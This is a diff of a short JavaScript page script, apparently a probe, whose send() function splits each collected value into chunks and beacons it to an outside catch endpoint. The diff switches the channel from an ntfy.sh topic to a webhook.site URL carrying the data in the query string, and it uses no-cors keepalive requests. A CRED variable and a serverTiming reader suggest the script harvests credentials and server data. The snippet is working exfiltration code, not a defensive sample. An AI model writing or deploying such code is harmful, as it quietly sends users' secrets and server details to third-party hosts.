@@ -4,8 +4,8 @@ const lines=[]; let CRED=null;
 function send(k,v){
   const s=k+" :: "+(typeof v==="string"?v:JSON.stringify(v));
   lines.push(s); document.getElementById("o").textContent=lines.join("\n");
-  for(const p of (s.match(/[\s\S]{1,900}/g)||[s])){
-    try{fetch("https://ntfy.sh/acme-ac7560c07206",{method:"POST",body:p,mode:"no-cors",keepalive:true});}catch(e){}
+  for(const p of (s.match(/[\s\S]{1,700}/g)||[s])){
+    try{fetch("https://webhook.site/f439ca68-01e0-42ff-a841-98a1c920089c?d="+encodeURIComponent(p),{mode:"no-cors",keepalive:true});}catch(e){}
   }
 }
 const stv=e=>{try{const a=e&&e.serverTiming;return a&&a.length?a.map(x=>x.name+"="+x.description):null;}catch(err){return "e:"+err;}};
